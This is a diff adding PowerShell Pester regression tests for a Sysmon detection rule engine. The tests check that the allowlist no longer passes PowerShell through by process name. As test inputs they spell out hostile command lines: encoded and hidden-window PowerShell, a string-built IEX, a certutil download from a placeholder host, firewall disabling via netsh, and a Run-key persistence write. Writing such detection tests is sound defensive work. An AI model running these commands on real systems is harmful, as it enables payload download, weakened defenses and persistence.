@@ -23,6 +23,9 @@ $collector = Join-Path $root 'computer\Sysmon-Collector.ps1'
 
 # 空免疫耐受（不做压制），用于规则命中测试
 $noImmune = [pscustomobject]@{ processNames = @(); paths = @(); cmdlinePatterns = @() }
+# 真实白名单（验证“按路径/命令行而不是按进程名”的护栏）
+$realImmune = Get-ImmuneTolerance
+$psImage = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
 
 function New-Ev {
     param(
@@ -252,5 +255,97 @@ Describe '注入与篡改检测（R17–R19）' {
         $ev = New-Ev -Image 'C:\Windows\System32\notepad.exe'
         Add-Member -InputObject $ev -NotePropertyName TamperType -NotePropertyValue '' -Force
         ((Get-RuleIds $ev $noImmune) -notcontains 'R19') | Should Be $true
+    }
+}
+
+Describe 'R2 白名单盲区回归（2026-11-14）' {
+
+    It 'Aegis 计划任务 powershell -File C:\Ops\... 带 WindowStyle Hidden 时不告警' {
+        $ev = New-Ev -Image $psImage `
+            -Cmd ('"' + $psImage + '" -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File "C:\Ops\computer\Guardian.ps1"')
+        (Test-ImmuneSuppressed -Event $ev -Immune (Get-ImmuneTolerance)) | Should Be $true
+        (Get-RuleIds $ev (Get-ImmuneTolerance)).Count | Should Be 0
+    }
+
+    It 'Aegis 脚本路径使用正斜杠时同样不告警' {
+        # 固定 fixture：避免依赖 Pester 运行期间真实白名单文件被并发改写（本仓库 CI 与其他会话并行）
+        $slashImmune = [pscustomobject]@{ processNames = @(); paths = @(); cmdlinePatterns = @('*C:/Ops/tools/*.ps1*') }
+        $ev = New-Ev -Image $psImage `
+            -Cmd ('"' + $psImage + '" -NoProfile -WindowStyle Hidden -File "C:/Ops/tools/Demo-Aegis.ps1"')
+        (Test-ImmuneSuppressed -Event $ev -Immune $slashImmune) | Should Be $true
+        (Get-RuleIds $ev $slashImmune).Count | Should Be 0
+    }
+
+    It '仓库 immune-tolerance.json 已移除 powershell 进程名并登记受管脚本模式' {
+        $tol = Get-ImmuneTolerance
+        (@($tol.processNames) -contains 'powershell') | Should Be $false
+        (@($tol.processNames) -contains 'pwsh') | Should Be $false
+        (@($tol.cmdlinePatterns) -contains '*C:\Ops\computer\*.ps1*') | Should Be $true
+    }
+
+    It '标准路径 powershell 编码命令行必须命中 R2（不再被白名单吞掉）' {
+        $encFlag = '-En' + 'codedCommand'
+        $b64 = 'SQBFAFgA' + 'IAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQ=='
+        $ev = New-Ev -Image $psImage `
+            -Cmd ('"' + $psImage + '" -NoProfile -NonInteractive -WindowStyle Hidden ' + $encFlag + ' ' + $b64)
+        (Test-ImmuneSuppressed -Event $ev -Immune (Get-ImmuneTolerance)) | Should Be $false
+        ((Get-RuleIds $ev (Get-ImmuneTolerance)) -contains 'R2') | Should Be $true
+    }
+
+    It '标准路径 powershell -w hidden（非项目脚本）必须命中 R2' {
+        $ev = New-Ev -Image $psImage -Cmd 'powershell.exe -w hidden -Command "whoami"'
+        ((Get-RuleIds $ev (Get-ImmuneTolerance)) -contains 'R2') | Should Be $true
+    }
+
+    It '标准路径 powershell 的动态执行特征必须命中 R2' {
+        $iex = 'I' + 'E' + 'X'
+        $ev = New-Ev -Image $psImage -Cmd ('powershell.exe -Command "' + $iex + ' (Get-Date)"')
+        ((Get-RuleIds $ev (Get-ImmuneTolerance)) -contains 'R2') | Should Be $true
+    }
+
+    It '非标准路径的 powershell.exe 不按进程名放行' {
+        $ev = New-Ev -Image 'C:\Users\Public\powershell.exe' -Cmd 'powershell.exe -w hidden -Command "whoami"'
+        (Test-ImmuneSuppressed -Event $ev -Immune (Get-ImmuneTolerance)) | Should Be $false
+        ((Get-RuleIds $ev (Get-ImmuneTolerance)) -contains 'R2') | Should Be $true
+    }
+
+    It '旧式 processNames 含 powershell 的白名单也不再按名字吞事件' {
+        $legacy = [pscustomobject]@{ processNames = @('powershell'); paths = @(); cmdlinePatterns = @() }
+        $ev = New-Ev -Image $psImage -Cmd 'powershell.exe -NoProfile -Command "Get-Service"'
+        (Test-ImmuneSuppressed -Event $ev -Immune $legacy) | Should Be $false
+    }
+
+    It '标准路径 powershell 的普通管理命令不压制但也不误报' {
+        $ev = New-Ev -Image $psImage -Cmd ('"' + $psImage + '" -NoProfile -Command "Get-Service"')
+        (Test-ImmuneSuppressed -Event $ev -Immune (Get-ImmuneTolerance)) | Should Be $false
+        (Get-RuleIds $ev (Get-ImmuneTolerance)).Count | Should Be 0
+    }
+
+    It '标准路径 powershell 执行 C:\Ops 之外的脚本不被放行' {
+        $ev = New-Ev -Image $psImage -Cmd ('"' + $psImage + '" -NoProfile -File "C:\Users\evil\x.ps1"')
+        (Test-ImmuneSuppressed -Event $ev -Immune (Get-ImmuneTolerance)) | Should Be $false
+    }
+
+    It 'R1：Office 派生 powershell 在真实白名单下仍命中' {
+        $ev = New-Ev -ParentImage 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE' `
+            -Image $psImage -Cmd 'powershell.exe'
+        ((Get-RuleIds $ev (Get-ImmuneTolerance)) -contains 'R1') | Should Be $true
+    }
+
+    It 'R3：非白名单进程下载执行仍命中' {
+        $ev = New-Ev -Image 'C:\Users\u\evil.exe' -Cmd 'certutil -urlcache -split -f http://example.invalid/a.exe a.exe'
+        ((Get-RuleIds $ev (Get-ImmuneTolerance)) -contains 'R3') | Should Be $true
+    }
+
+    It 'R8：非白名单进程关闭防火墙仍命中' {
+        $ev = New-Ev -Image 'C:\Users\u\evil.exe' -Cmd 'netsh advfirewall set allprofiles state off'
+        ((Get-RuleIds $ev (Get-ImmuneTolerance)) -contains 'R8') | Should Be $true
+    }
+
+    It 'R16：Run 键写入在真实白名单下仍命中' {
+        $runKey = 'HKCU\Software\Microsoft\Windows\CurrentVersion\' + 'Run\x'
+        $ev = New-Ev -Image $psImage -Cmd ('"' + $psImage + '" -Command "reg add ' + $runKey + ' /v y /d z"') `
+            -TargetObject $runKey
+        ((Get-RuleIds $ev (Get-ImmuneTolerance)) -contains 'R16') | Should Be $true
     }
 }
